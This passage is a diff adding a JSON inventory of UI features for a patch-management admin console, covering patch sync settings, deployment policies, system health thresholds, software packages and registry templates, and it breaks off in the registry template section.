@@ -1,0 +1,769 @@
+{
+  "name": "Patch Management (Admin Card)",
+  "stats": { "pages": 5, "features": 353, "tests": 225, "improvements": 50 },
+  "pg": [
+    { "id": "pm", "name": "Patch Management", "icon": "&#128737;", "color": "var(--ac)" }
+  ],
+  "features": [
+    {
+      "id": "patch-administration",
+      "title": "Patch Administration",
+      "icon": "&#128295;",
+      "group": "pm",
+      "route": "/admin/patch-management/patch-settings",
+      "groups": [
+        {
+          "name": "Patch Repository",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "Patch Database status card displays last sync date/time (formatDateTime) or --- when null." },
+            { "tag": "PAGE LOAD", "text": "Process status subtitle shows (process_is_running) when a sync is already in progress." },
+            { "tag": "PAGE LOAD", "text": "getPatchApprovalPolicyApi() pre-fetches approval policy data for Patch Control tab consumption." },
+            { "tag": "HEADER", "text": "Update Now button disabled while sync is running; shows loading spinner; calls updatePatchManuallApi()." },
+            { "tag": "HEADER", "text": "last_updated_on: [formatted date] displayed beside Update Now." },
+            { "tag": "FORM", "text": "Enable Schedule toggle updates formData.enableSchedule." },
+            { "tag": "FORM", "text": "Schedule Type read-only text (schedule_type: daily) shown when Enable Schedule is ON." },
+            { "tag": "FORM", "text": "Recurring Start Hour picker — required when enableSchedule=true." },
+            { "tag": "FORM", "text": "Notify To technician picker — multi-select, optional." },
+            { "tag": "FORM", "text": "Proxy Server picker — searchable, filtered to configure_manually/dmz types; optional." },
+            { "tag": "FORM", "text": "Patch Category multi-select — required, stores patchUpdateCategories." },
+            { "tag": "FORM", "text": "Platform multi-select (OS) — required, disabled on edit (cannot change after initial creation)." },
+            { "tag": "FORM", "text": "Update button — type submit with loading spinner." },
+            { "tag": "FORM", "text": "Cancel button — link to admin route." },
+            { "tag": "PAGE LOAD", "text": "Recommended Action card for File Server with a Configure link that navigates to the File Server tab." }
+          ]
+        },
+        {
+          "name": "Application Updates (Third-Party)",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "getPatchDetailsApi() initializes third-party application array." },
+            { "tag": "FORM", "text": "Third-Party Settings collapse panel with header toggle switch (thirdPartyPatchEnabled)." },
+            { "tag": "FORM", "text": "Inline MSwitch toggle inside collapse header (can be toggled with @click.stop)." },
+            { "tag": "FORM", "text": "Third-Party Application multi-selection component — visible only when thirdPartyPatchEnabled=true." },
+            { "tag": "FORM", "text": "Update button — submits via updatePatchApi(formData)." },
+            { "tag": "FORM", "text": "Cancel button navigates to admin route." }
+          ]
+        },
+        {
+          "name": "File Server — Configuration",
+          "items": [
+            { "tag": "FORM", "text": "Remove Superseded Patches toggle." },
+            { "tag": "FORM", "text": "Remove Older Patches toggle." },
+            { "tag": "FORM", "text": "Older Release Months number input (conditional on Remove Older Patches) — rules min_value:3|max_value:24|nonzero." },
+            { "tag": "FORM", "text": "Notify on Space Over-Utilization toggle." },
+            { "tag": "FORM", "text": "Threshold Size number input (conditional on Notify toggle) — min_value:1|nonzero, precision 0." },
+            { "tag": "FORM", "text": "Notify To technician multi-picker (conditional on Notify toggle)." },
+            { "tag": "FORM", "text": "Update button → updateStorageConfigApi(formData)." },
+            { "tag": "FORM", "text": "Cancel button." }
+          ]
+        },
+        {
+          "name": "File Server — Server List",
+          "items": [
+            { "tag": "TOOLBAR", "text": "FlotoSearchBar — module FILE_SERVER, no keywords, no save-search." },
+            { "tag": "TOOLBAR", "text": "Filter dropdown — All / Archived (default: All)." },
+            { "tag": "TOOLBAR", "text": "Refresh circular icon button (sync icon) with tooltip." },
+            { "tag": "TABLE", "text": "Columns: Name (with status dot), Host Name, IP Address, Server URL, OS Name, Last Refresh Call Time, Credential Profile, Version, Primary Server (Yes/No), Actions." },
+            { "tag": "ROW ACTION", "text": "Test Connection icon button — opens confirm modal, calls testFileServerApi()." },
+            { "tag": "ROW ACTION", "text": "Edit pencil opens inline edit form." },
+            { "tag": "ROW ACTION", "text": "Delete button (FlotoDeleteBtn) with confirmation + bulk error handling." },
+            { "tag": "BULK ACTION", "text": "Delete / Upgrade bulk actions (visible when filter is not Archived)." },
+            { "tag": "MODAL", "text": "Test Connection confirmation (confirm_test_connection)." },
+            { "tag": "FORM", "text": "Server Name — required, short_text." },
+            { "tag": "FORM", "text": "Server URL — required; addon suffix FILESERVER_HOST_SUFFIX." },
+            { "tag": "FORM", "text": "Update/Cancel buttons on inline form." }
+          ]
+        },
+        {
+          "name": "File Server — Credential Profile & Build",
+          "items": [
+            { "tag": "TABLE", "text": "CredentialProfileList component — selectable, searchable, bulk-action capable; credentialType=FILE_SERVER." },
+            { "tag": "HEADER", "text": "Build History button opens 60% drawer." },
+            { "tag": "DRAWER", "text": "Build History drawer columns: File Server Name, Platform, Status, Version, Remark, Updated Time." },
+            { "tag": "DRAWER", "text": "Build history search bar." },
+            { "tag": "TABLE", "text": "Build table columns: Platform (tc), Build (checkmark/x + version), Actions." },
+            { "tag": "ROW ACTION", "text": "FlotoAttachment upload — .msi for Windows, no-ext for Unix; max 1 file; progress spinner; calls updateFileServerBuildApi()." },
+            { "tag": "PAGE LOAD", "text": "Recommended Action card for Patch Control with link." }
+          ]
+        },
+        {
+          "name": "Network Distribution — Bandwidth",
+          "items": [
+            { "tag": "FORM", "text": "Enable Bandwidth Saver toggle." },
+            { "tag": "FORM", "text": "Max Download Speed from Internet — min_value:0|max_value:104857600, precision 0." },
+            { "tag": "FORM", "text": "Max Download Speed from File Server (→ distribution server) — same rules." },
+            { "tag": "FORM", "text": "Max Download Speed in Agent — same rules." },
+            { "tag": "FORM", "text": "Helper text: enter_zero_for_unlimited_download_speed." },
+            { "tag": "FORM", "text": "Update button → updateBandwidthUtilizationApi." },
+            { "tag": "FORM", "text": "Cancel button." }
+          ]
+        },
+        {
+          "name": "Network Distribution — Relay Server",
+          "items": [
+            { "tag": "FORM", "text": "Allow Relay Server to Download from Internet toggle." },
+            { "tag": "FORM", "text": "Remote Office multi-select (conditional on toggle)." },
+            { "tag": "FORM", "text": "Submit → updateRelayServerConfigurationApi." },
+            { "tag": "FORM", "text": "Cancel button." }
+          ]
+        },
+        {
+          "name": "Patch Control — Approval Policy",
+          "items": [
+            { "tag": "FORM", "text": "Radio group: Pre-Approved / Manually Approve / Test and Approve (required)." },
+            { "tag": "FORM", "text": "Test and Approve hour input (conditional on few_patches_will_approved_by_test)." },
+            { "tag": "FORM", "text": "Update/Cancel buttons." }
+          ]
+        },
+        {
+          "name": "Patch Control — Decline Policy",
+          "items": [
+            { "tag": "HEADER", "text": "Create Patch Decline Policy primary button." },
+            { "tag": "TABLE", "text": "Columns: Name, Description, Computer Group IDs (All / Specific Group N), Actions." },
+            { "tag": "FORM", "text": "Decline Policy Name — required, short_text." },
+            { "tag": "FORM", "text": "Description textarea — 2 rows, optional, description rule." },
+            { "tag": "FORM", "text": "Computer Group radio: All Computers / Specific Groups." },
+            { "tag": "FORM", "text": "Computer Group Picker (conditional on Specific Groups) — required multi-select." },
+            { "tag": "FORM", "text": "OS Platform picker — required, disabled on edit." },
+            { "tag": "FORM", "text": "Application/Severity selection (OsApplicationSelectionComponent) — required, filters by platform." },
+            { "tag": "FORM", "text": "Create/Update + Cancel buttons." },
+            { "tag": "ROW ACTION", "text": "Edit (pencil) and Delete (FlotoDeleteBtn with confirmation) buttons." },
+            { "tag": "PAGE LOAD", "text": "Recommended Action card for Deployment Management with link." }
+          ]
+        },
+        {
+          "name": "OS Vendor Patches — Red Hat",
+          "items": [
+            { "tag": "FORM", "text": "Patching Method radio: Agent Nomination / Satellite Server." },
+            { "tag": "MODAL", "text": "Method Change confirmation modal (red_hat_patching_method_update) with processing state." },
+            { "tag": "TABLE", "text": "Agent Nomination table (Agent ID / Host / Category / Last Sync / Repo Sync Status / Actions) — visible in Agent Nomination mode." },
+            { "tag": "FORM", "text": "Agent Nomination inline edit form (uses AgentNominationForm component)." },
+            { "tag": "ROW ACTION", "text": "Edit button on each nomination row." },
+            { "tag": "TAB", "text": "Satellite Server sub-section: Server Settings component." },
+            { "tag": "TAB", "text": "Satellite Server sub-section: Patch Repositories list." }
+          ]
+        },
+        {
+          "name": "OS Vendor Patches — SUSE",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "Setup Instructions info card — 4 numbered steps (sign in to SUSE Customer Center, pick subscription, copy code, paste under Actions)." },
+            { "tag": "TABLE", "text": "SUSE Repositories table: OS Variant, Name, End Date, Last Repo Sync Time, Actions." },
+            { "tag": "ROW ACTION", "text": "Set Registration Code button (key icon) opens 400px popover." },
+            { "tag": "FORM", "text": "Registration Code password input — required, placeholder Ex.9FQ8L2K7MZ4A6R." },
+            { "tag": "FORM", "text": "Save button → updateSuseTokenApi(id, {token})." },
+            { "tag": "FORM", "text": "Cancel button (disabled during processing)." },
+            { "tag": "TABLE", "text": "Available Repositories sub-tab — Name, URL (clickable external), Description, Distro Target." }
+          ]
+        },
+        {
+          "name": "Deployment Notification",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "getDeploymentNotificationApi() loads current config." },
+            { "tag": "FORM", "text": "Frequency number input — min_value:1|max_value:24, precision 0; addon label hours." },
+            { "tag": "FORM", "text": "Next Execution Time read-only (formatted datetime)." },
+            { "tag": "FORM", "text": "Update → updateDeploymentNotificationApi." },
+            { "tag": "FORM", "text": "Cancel button." }
+          ]
+        },
+        {
+          "name": "Patch Audit",
+          "items": [
+            { "tag": "HEADER", "text": "Date range text (startDate - endDate)." },
+            { "tag": "HEADER", "text": "Filter button toggles AuditFilterPicker drawer." },
+            { "tag": "HEADER", "text": "Refresh + Download (PDF/Excel; visible when items exist); AuditFilterPicker allowed fields technicianIds, displayName, ipAddress." }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "deployment-management",
+      "title": "Deployment Management",
+      "icon": "&#128230;",
+      "group": "pm",
+      "route": "/admin/patch-management/deployment-management",
+      "groups": [
+        {
+          "name": "Deployment Policy Configuration",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "Page header with 'Deployment Policy (Plural)' title and subtitle." },
+            { "tag": "HEADER", "text": "Create Deployment Policy primary button (prepend new item mode)." },
+            { "tag": "TABLE", "text": "Columns: Name (clickable), Description, Actions (120px)." },
+            { "tag": "ROW ACTION", "text": "Edit pencil opens inline form." },
+            { "tag": "ROW ACTION", "text": "Delete confirmation 'Confirm delete Deployment Policy?'." },
+            { "tag": "FORM", "text": "Name — required, short_text." },
+            { "tag": "FORM", "text": "Description textarea — 4 rows, max 4000 chars, optional." },
+            { "tag": "FORM", "text": "Initial Deployment On radio: System Start Up / On Next Cycle." },
+            { "tag": "FORM", "text": "Deployment Days multi-select (conditional on On Next Cycle) — required; Sunday–Saturday, multiple allowed." },
+            { "tag": "FORM", "text": "Deployment Time From picker (conditional) — required." },
+            { "tag": "FORM", "text": "Deployment Time To picker (conditional) — required; must be ≥120 minutes after From." },
+            { "tag": "FORM", "text": "Reboot Policy radio: Reboot / Shutdown / Do Nothing." },
+            { "tag": "FORM", "text": "Skip Reboot/Shutdown if Not Required checkbox (conditional)." },
+            { "tag": "FORM", "text": "Stop Reboot/Shutdown While Install/Uninstall Running toggle." },
+            { "tag": "FORM", "text": "Show Notification toggle." },
+            { "tag": "FORM", "text": "Notification Title (conditional) — required, short_text." },
+            { "tag": "FORM", "text": "Notification Message (conditional) — required, 1–255 chars." },
+            { "tag": "FORM", "text": "Allow to Skip Deployment checkbox." },
+            { "tag": "FORM", "text": "Force Deployment (Days) (conditional) — number 1–5." },
+            { "tag": "FORM", "text": "Show Reboot/Shutdown Notification toggle (conditional on reboot/shutdown policy)." },
+            { "tag": "FORM", "text": "Reboot Notification Title/Message (conditional) — required." },
+            { "tag": "FORM", "text": "Allow User to Postpone Reboot toggle." },
+            { "tag": "FORM", "text": "Allowed Postpone Intervals array (conditional) — Time (0–99) + Unit (Minutes/Hours/Days); add/remove rows." },
+            { "tag": "FORM", "text": "Update/Create + Cancel buttons." },
+            { "tag": "PAGE LOAD", "text": "Defaults: Initiate Policy on_next_cycle; Reboot Policy do_nothing; Force Days 2; Days = all 7; From 00:00; To 23:59." }
+          ]
+        },
+        {
+          "name": "Remote Office Configuration",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "Page title 'Remote Office (Plural)' with subtitle." },
+            { "tag": "HEADER", "text": "Create Remote Office primary button." },
+            { "tag": "TABLE", "text": "Columns: Name (clickable), Managed Computer (clickable count), Proxy Server, File Server, Actions." },
+            { "tag": "ROW ACTION", "text": "Edit pencil (hidden when !updateableOob)." },
+            { "tag": "ROW ACTION", "text": "Delete (hidden when !deleteableOob) confirmation." },
+            { "tag": "ROW ACTION", "text": "Managed Computer count click opens drawer with ComputerList." },
+            { "tag": "DRAWER", "text": "Managed Computer drawer — Cancel to close." },
+            { "tag": "FORM", "text": "Name — required, short_text." },
+            { "tag": "FORM", "text": "Proxy Server searchable picker — filtered to configure_manually / dmz." },
+            { "tag": "FORM", "text": "File Server searchable picker." },
+            { "tag": "FORM", "text": "Description textarea — 4 rows, max 4000." },
+            { "tag": "FORM", "text": "Managed Computer section (required) with Add Computer link + ComputerList + delete-per-row." },
+            { "tag": "DRAWER", "text": "Add Computer drawer — hides architecture, loggedOnUser, patchEnabled, healthType; excludes already-selected IDs; module REMOTE_OFFICE." },
+            { "tag": "FORM", "text": "Create/Update + Cancel buttons." }
+          ]
+        },
+        {
+          "name": "Endpoints and Groups — Endpoint Scope",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "Page title 'Endpoint Scope' with subtitle." },
+            { "tag": "HEADER", "text": "Total Endpoints display Total End Points: N/Limit." },
+            { "tag": "HEADER", "text": "Add Computer drawer — module AGENT; excludes endpointcomputerExcludeSearchParams; refreshes list + reports bulk-update errors." },
+            { "tag": "TOOLBAR", "text": "FlotoSearchBar — module AGENT, no keywords, no save-search, no persist-criteria; excludes tags and special params." },
+            { "tag": "TOOLBAR", "text": "Bulk Update Error alert with View Error Details drawer link + dismiss button." },
+            { "tag": "TABLE", "text": "Columns: Name (with green/yellow status dot), Host Name, IP Address, Poller, OS Name, Agent Version, Credential Profile, Service Pack, Architecture, Remote Office (tag), Actions." },
+            { "tag": "ROW ACTION", "text": "Delete with Confirm remove Computer?; refreshes license count after deletion." },
+            { "tag": "BULK ACTION", "text": "Delete selected endpoints." },
+            { "tag": "PAGE LOAD", "text": "Agents filtered by patchEnabled=true." }
+          ]
+        },
+        {
+          "name": "Endpoints and Groups — Computer Groups",
+          "items": [
+            { "tag": "HEADER", "text": "Create Computer Group button (create-computer-group-btn) → routes to create page." },
+            { "tag": "TABLE", "text": "Columns: Name, Description, Total Computer, Actions." },
+            { "tag": "ROW ACTION", "text": "Edit pencil → routes to edit page with group ID." },
+            { "tag": "ROW ACTION", "text": "Delete with Confirm delete Computer Group?." }
+          ]
+        },
+        {
+          "name": "Create/Edit Computer Group (sub-page)",
+          "items": [
+            { "tag": "HEADER", "text": "Dynamic title — Edit or Create Computer Group with back link." },
+            { "tag": "FORM", "text": "Name (half width) — required, short_text." },
+            { "tag": "FORM", "text": "Description textarea (half width, 5 rows) — optional." },
+            { "tag": "FORM", "text": "Managed Computer section (full width) — required; ComputerSelectionComponent with dynamic height, scrollable table, multi-select." },
+            { "tag": "FORM", "text": "Create/Update button (create-update-btn) — dynamic label." },
+            { "tag": "PAGE LOAD", "text": "Edit mode fetches group detail then populates form." }
+          ]
+        },
+        {
+          "name": "Agent Nomination",
+          "items": [
+            { "tag": "TABLE", "text": "Columns: Agent ID (dropdown showing name), Host Name, Nomination Category (tc), Last Sync Time (datetime or ---), Repo Sync Status (tc), Actions (80px)." },
+            { "tag": "ROW ACTION", "text": "Edit pencil opens inline edit form." },
+            { "tag": "FORM", "text": "Agent ID picker — searchable, populated from agentsApi." },
+            { "tag": "FORM", "text": "Nomination Category dropdown — disabled, no clear; options Workstation / Desktop / Server." },
+            { "tag": "FORM", "text": "Repo Sync Status dropdown — disabled; options In Progress / Success / Failed." },
+            { "tag": "FORM", "text": "Last Sync Time date picker — disabled, showtime enabled." },
+            { "tag": "FORM", "text": "Update + Cancel buttons." },
+            { "tag": "PAGE LOAD", "text": "Form submission calls updateAgentNominationApi." },
+            { "tag": "PAGE LOAD", "text": "agentIdOptions fetched on mount." }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "system-health-settings",
+      "title": "System Health Settings",
+      "icon": "&#128161;",
+      "group": "pm",
+      "route": "/admin/patch-management/system-health-settings",
+      "groups": [
+        {
+          "name": "Page Layout & Load",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "AdminPage wrapper renders the page shell." },
+            { "tag": "PAGE LOAD", "text": "Dual-view layout: read-only card (default) or inline edit form." },
+            { "tag": "PAGE LOAD", "text": "getSystemHealthSettingsApi() fetches current policy on mount." },
+            { "tag": "PAGE LOAD", "text": "Dual-object init: settings (display) + formData (editable)." },
+            { "tag": "PAGE LOAD", "text": "No loading skeleton — fields appear blank until data arrives." },
+            { "tag": "PAGE LOAD", "text": "SystemHealthSettingsItem child component renders read-only display." },
+            { "tag": "PAGE LOAD", "text": "Gradient-bordered card styling for read-only card." },
+            { "tag": "HEADER", "text": "Edit pencil icon button in card header toggles edit mode." },
+            { "tag": "PAGE LOAD", "text": "API endpoint: /systemHealthPolicy." }
+          ]
+        },
+        {
+          "name": "Settings Form",
+          "items": [
+            { "tag": "FORM", "text": "70% width form container when in edit mode." },
+            { "tag": "FORM", "text": "Vertical form layout (fields stack)." },
+            { "tag": "FORM", "text": "'Highly Vulnerable' section header + divider." },
+            { "tag": "FORM", "text": "Highly Vulnerable Critical Severity number input — min_value:0|numeric|max_value:2147483647." },
+            { "tag": "FORM", "text": "Highly Vulnerable Important Severity number input — same rules, 100px width." },
+            { "tag": "FORM", "text": "Highly Vulnerable Moderate Severity number input." },
+            { "tag": "FORM", "text": "Highly Vulnerable Low Severity number input." },
+            { "tag": "FORM", "text": "'Vulnerable' section header + divider." },
+            { "tag": "FORM", "text": "Vulnerable Critical / Important / Moderate / Low Severity number inputs (4 total) with same rules." },
+            { "tag": "FORM", "text": "Consider Only Approved Patch MSwitch (consider-only-approved-patch)." },
+            { "tag": "FORM", "text": "Numeric field validation via FlotoFormItem rules." },
+            { "tag": "FORM", "text": "Flex row layout: 100px input + label text aligned right." },
+            { "tag": "FORM", "text": "All numeric inputs fixed at width: 100px for visual consistency." },
+            { "tag": "FORM", "text": "precision=0 on all numbers — integers only, no decimals." },
+            { "tag": "FORM", "text": "MDivider between Highly Vulnerable and Vulnerable sections." },
+            { "tag": "FORM", "text": "All form field IDs prefixed (highly-vulnerable-*, vulnerable-*, consider-only-approved-patch)." }
+          ]
+        },
+        {
+          "name": "Form Actions & State",
+          "items": [
+            { "tag": "FORM", "text": "Update primary button — triggers validation and updateSystemHealthSettingsApi()." },
+            { "tag": "FORM", "text": "Update button loading spinner during processing." },
+            { "tag": "FORM", "text": "Cancel button — exits edit without saving; resets formData." },
+            { "tag": "FORM", "text": "Cancel reverts unsaved changes to last saved settings object." },
+            { "tag": "PAGE LOAD", "text": "After save: isEditing=false and card re-renders with new values." },
+            { "tag": "PAGE LOAD", "text": "Success toast 'updated_successfully: system_health_settings'." },
+            { "tag": "PAGE LOAD", "text": "Display and form share one reactive formData to stay in sync." },
+            { "tag": "FORM", "text": "Update button re-submits on validation failure (no silent skip)." }
+          ]
+        },
+        {
+          "name": "Read-Only Display",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "Read-only values format: {threshold} - {Severity Label} (e.g., 5 - Critical Severity)." },
+            { "tag": "PAGE LOAD", "text": "Zero-as-default display: highlyVulnerableCriticalPatch || 0." },
+            { "tag": "PAGE LOAD", "text": "Read-only toggle rendered with cursor-default class (non-interactive)." },
+            { "tag": "PAGE LOAD", "text": "FlotoFormItemReadOnly wrappers for each read-only field." }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "packages",
+      "title": "Packages",
+      "icon": "&#128230;",
+      "group": "pm",
+      "route": "/admin/packages",
+      "groups": [
+        {
+          "name": "List View",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "AdminPage title 'Packages'." },
+            { "tag": "TOOLBAR", "text": "Search input with icon prefix, placeholder 'Search', filters by displayName." },
+            { "tag": "HEADER", "text": "Add Package primary button → routes to create view." },
+            { "tag": "TABLE", "text": "ID column — labelled ID but displays displayName." },
+            { "tag": "TABLE", "text": "Name column — clickable link to edit view." },
+            { "tag": "TABLE", "text": "Version column — --- when empty." },
+            { "tag": "TABLE", "text": "Architecture column — resolved from architectureOptions." },
+            { "tag": "TABLE", "text": "Package Type column — MSI / EXE / Script / ZIP / Application (from packageFileTypeOptions)." },
+            { "tag": "TABLE", "text": "Vendor column — resolved from vendor catalog; --- when none." },
+            { "tag": "TABLE", "text": "Actions column (120px)." },
+            { "tag": "ROW ACTION", "text": "Edit pencil navigates to edit view." },
+            { "tag": "ROW ACTION", "text": "Delete trash (conditional on item.canDelete) with confirmation 'Confirm delete item: Packages'." },
+            { "tag": "PAGE LOAD", "text": "FlotoCrudContainer pagination." },
+            { "tag": "TOOLBAR", "text": "Auto-refresh list on search change." }
+          ]
+        },
+        {
+          "name": "Create/Edit — Basic Info",
+          "items": [
+            { "tag": "FORM", "text": "Package Name — required, max 255 (short_text), auto-focus on create." },
+            { "tag": "FORM", "text": "OS Platform dropdown — required, not-clearable, Windows/Mac/Unix; disabled when !canEdit; resets form on change." },
+            { "tag": "FORM", "text": "Description textarea — 2 rows, max 255." },
+            { "tag": "FORM", "text": "Architecture picker — hides none and all; required when fileType !== script." },
+            { "tag": "FORM", "text": "Version text input — optional." },
+            { "tag": "FORM", "text": "Vendor picker — optional, loads from catalog." }
+          ]
+        },
+        {
+          "name": "Package Type + Location",
+          "items": [
+            { "tag": "FORM", "text": "Package Type radio — MSI / EXE / Script / ZIP / Application; filtered by osPlatform; resets form on change." },
+            { "tag": "FORM", "text": "Package Location radio — Shared Directory / Local Computer." }
+          ]
+        },
+        {
+          "name": "Shared Directory",
+          "items": [
+            { "tag": "FORM", "text": "Shared Drive File Path component (conditional) — required; multiple paths allowed." },
+            { "tag": "FORM", "text": "Add Path link (plus icon) opens popover." },
+            { "tag": "MODAL", "text": "Path Entry popover — Path field required, subject validation." },
+            { "tag": "TABLE", "text": "Path List table — resizable columns, sticky headers." },
+            { "tag": "ROW ACTION", "text": "Copy Path to clipboard (tooltip feedback)." },
+            { "tag": "ROW ACTION", "text": "Delete Path with confirmation." }
+          ]
+        },
+        {
+          "name": "Local Computer",
+          "items": [
+            { "tag": "FORM", "text": "Upload Package File — max 1 file; extensions vary by OS + file type." }
+          ]
+        },
+        {
+          "name": "MSI / MSP (fileType=msi)",
+          "items": [
+            { "tag": "FORM", "text": "MSI/MSP File Name (Install) — required, short_text." },
+            { "tag": "FORM", "text": "MSP Arguments (Install) — max 255; required when .zip files attached." },
+            { "tag": "FORM", "text": "MSI/MSP File Name (Uninstall) — required, short_text." },
+            { "tag": "FORM", "text": "MSP Arguments (Uninstall) — same conditional." }
+          ]
+        },
+        {
+          "name": "EXE (fileType=exe)",
+          "items": [
+            { "tag": "FORM", "text": "Command Argument (Install) — required, subject validation; note about disabled commands." },
+            { "tag": "FORM", "text": "Command Argument (Uninstall) — required, subject validation." }
+          ]
+        },
+        {
+          "name": "Script / ZIP / Application",
+          "items": [
+            { "tag": "FORM", "text": "Command/Script Path (Install) — conditional required; label changes per OS." },
+            { "tag": "FORM", "text": "Application Install Command — optional (Windows requires it); Mac Uninstall is required." },
+            { "tag": "FORM", "text": "ZIP — both Install and Uninstall command/script paths; conditional required." }
+          ]
+        },
+        {
+          "name": "Pre/Post Installation Actions (Windows)",
+          "items": [
+            { "tag": "FORM", "text": "Pre-Deployment Actions section header (Windows only)." },
+            { "tag": "FORM", "text": "Add Pre-Deployment Action button opens list." },
+            { "tag": "TABLE", "text": "Pre-Installation action items — sortable numbered list." },
+            { "tag": "FORM", "text": "Post-Deployment Actions section header (Windows only)." },
+            { "tag": "FORM", "text": "Add Post-Deployment Action button opens list." },
+            { "tag": "TABLE", "text": "Post-Installation action items — sortable numbered list." },
+            { "tag": "FORM", "text": "Per row: Action Type radio (Install / Uninstall)." },
+            { "tag": "FORM", "text": "Per row: Command Arguments input — required, subject validation." },
+            { "tag": "ROW ACTION", "text": "Per row: Drag handle for reorder." },
+            { "tag": "ROW ACTION", "text": "Per row: Delete action button." },
+            { "tag": "FORM", "text": "Per row: Exit Code number field — optional." },
+            { "tag": "FORM", "text": "Per row: File attachment — max 1 file, .vbs/.ps1/.bat." },
+            { "tag": "FORM", "text": "Per row: Proceed Installation switch — label changes per action type." }
+          ]
+        },
+        {
+          "name": "Form Actions",
+          "items": [
+            { "tag": "HEADER", "text": "Add (create) / Update (edit) primary button — loading spinner, redirects to list on success." },
+            { "tag": "HEADER", "text": "Cancel button navigates back." },
+            { "tag": "HEADER", "text": "Back link (edit page only)." },
+            { "tag": "HEADER", "text": "Dynamic page title — Add Package / Edit Package / Package Details (read-only)." },
+            { "tag": "HEADER", "text": "Read-only mode (disabled=true or ?disabled) hides Edit/Back/Update." }
+          ]
+        },
+        {
+          "name": "Conditional Visibility & Validation",
+          "items": [
+            { "tag": "FORM", "text": "Architecture required only when fileType !== script." },
+            { "tag": "FORM", "text": "Command required only when fileType !== script." },
+            { "tag": "FORM", "text": "File Types filtered per OS (Windows: MSI/EXE/Script/ZIP; Mac/Unix: Script/Application/ZIP)." },
+            { "tag": "FORM", "text": "Allowed extensions dynamic per OS + file type combo." },
+            { "tag": "FORM", "text": "MSP Arguments required only when .zip files are uploaded." },
+            { "tag": "FORM", "text": "RTL support — command note positioned absolutely based on isRtl." },
+            { "tag": "PAGE LOAD", "text": "Content loader (skeleton) while fetching edit data." },
+            { "tag": "FORM", "text": "OS Platform change resets files / paths / installation actions." },
+            { "tag": "FORM", "text": "File Location change resets files / paths." },
+            { "tag": "FORM", "text": "Uninstallation Action block renders for MSI / EXE / Script / ZIP / Application." },
+            { "tag": "FORM", "text": "All form field IDs named (name-input, architecture-picker, etc.)." },
+            { "tag": "FORM", "text": "Auto-focus on first field on create." },
+            { "tag": "FORM", "text": "Form submission returns to list on success with toast." }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "registry-template",
+      "title": "Registry Template",
+      "icon": "&#128221;",
+      "group": "pm",
+      "route": "/admin/registry-template",
+      "groups": [
+        {
+          "name": "List View",
+          "items": [
+            { "tag": "PAGE LOAD", "text": "AdminPage title 'Registry Template'." },
+            { "tag": "TOOLBAR", "text": "Search input (icon prefix, placeholder 'Search'), filters by name." },
+            { "tag": "HEADER", "text": "Add Registry Template primary button (add-registry-template-btn)." },
+            { "tag": "TABLE", "text": "Name column — clickable link to edit." },
+            { "tag": "TABLE", "text": "Description column." },
+            { "tag": "TABLE", "text": "Actions column (120px)." },
+            { "tag": "ROW ACTION", "text": "Edit pencil navigates to edit view." },
+            { "tag": "ROW ACTION", "text": "Delete trash (conditional on canDelete) — 'Confirm delete item: Registry Template'." },
+            { "tag": "PAGE LOAD", "text": "FlotoCrudContainer pagination." },
+            { "tag": "TOOLBAR", "text": "Auto-refresh list on search change." }
+          ]
+        },
+        {
+          "name": "Create/Edit — Basic Info",
+          "items": [
+            { "tag": "FORM", "text": "Template Name — required, max 255 short_text, auto-focus on create." },
+            { "tag": "FORM", "text": "Description textarea — 2 rows, max 255, optional." }
+          ]
+        },
+        {
+          "name": "Registry Items Section",
+          "items": [
+            { "tag": "FORM", "text": "Section divider 'Registry Items (plural)'." },
+            { "tag": "FORM", "text": "Registry Items component — required (list must have >= 1 item)." },
+            { "tag": "FORM", "text": "Add Registry Item primary button (add-registry-item-btn)." }
+          ]
+        },
+        {
+          "name": "Registry Item List Table",
+          "items": [
+            { "tag": "TABLE", "text": "Operation column — Add Key / Delete Key / Add Value / Set Value / Delete Value." },
+            { "tag": "TABLE", "text": "Header Key column — HKEY_LOCAL_MACHINE / HKEY_CURRENT_USER / etc." },
+            { "tag": "TABLE", "text": "Sub Key column — registry path/key." },
+            { "tag": "TABLE", "text": "Data Type column — REG_SZ / REG_DWORD / REG_BINARY / etc." },
+            { "tag": "TABLE", "text": "Value Name column." },
+            { "tag": "TABLE", "text": "Value Data column." },
+            { "tag": "TABLE", "text": "Actions column — Edit & Delete buttons." },
+            { "tag": "ROW ACTION", "text": "Edit pencil opens inline item form." },
+            { "tag": "ROW ACTION", "text": "Delete icon with confirmation." }
+          ]
+        },
+        {
+          "name": "Registry Item Form (Inline Modal)",
+          "items": [
+            { "tag": "MODAL", "text": "Dynamic title — Add / Edit Registry Item." },
+            { "tag": "FORM", "text": "Operation dropdown — required; options list as per columns above." },
+            { "tag": "FORM", "text": "Header Key dropdown — required." },
+            { "tag": "FORM", "text": "Sub Key — required, max 2000 (subject)." },
+            { "tag": "FORM", "text": "Data Type dropdown — required when itemAction is not add_key/delete_key." },
+            { "tag": "FORM", "text": "Value Name — required when itemAction is not add_key/delete_key; subject validation." },
+            { "tag": "FORM", "text": "Dynamic Variable plus icon next to Value Name opens drawer." },
+            { "tag": "FORM", "text": "Value Data — required when itemAction is not delete_value, max 2000." },
+            { "tag": "FORM", "text": "Dynamic Variable plus icon next to Value Data opens drawer." },
+            { "tag": "FORM", "text": "Description textarea — optional, max 255." },
+            { "tag": "FORM", "text": "Add/Update button (add-update-btn)." },
+            { "tag": "FORM", "text": "Cancel button (cancel-btn)." },
+            { "tag": "FORM", "text": "Data Type / Value Name / Value Data hidden when itemAction is add_key or delete_key." },
+            { "tag": "FORM", "text": "Value Data hidden when itemAction = delete_value." },
+            { "tag": "FORM", "text": "Switching to add_key / delete_key resets valueName/valueData to null." }
+          ]
+        },
+        {
+          "name": "Dynamic Variable Drawer",
+          "items": [
+            { "tag": "DRAWER", "text": "Title 'Assign Dynamic Variable'." },
